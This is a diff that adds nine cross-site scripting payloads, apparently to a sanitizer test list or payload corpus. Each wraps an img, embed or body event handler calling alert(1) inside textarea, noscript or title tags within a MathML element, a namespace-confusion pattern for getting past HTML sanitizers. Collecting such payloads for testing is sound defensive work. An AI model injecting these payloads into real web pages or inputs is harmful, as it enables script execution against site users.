@@ -1,0 +1,9 @@
+<math><textarea><img src onerror=alert(1)></textarea></math>
+<math><textarea><embed src=1 onerror=alert(1) type=image/gif></textarea></math>
+<math><textarea><body onload=alert(1)></textarea></math>
+<math><noscript><img src onerror=alert(1)></noscript></math>
+<math><noscript><embed src=1 onerror=alert(1) type=image/gif></noscript></math>
+<math><noscript><body onload=alert(1)></noscript></math>
+<math><title><img src onerror=alert(1)></title></math>
+<math><title><embed src=1 onerror=alert(1) type=image/gif></title></math>
+<math><title><body onload=alert(1)></title></math>
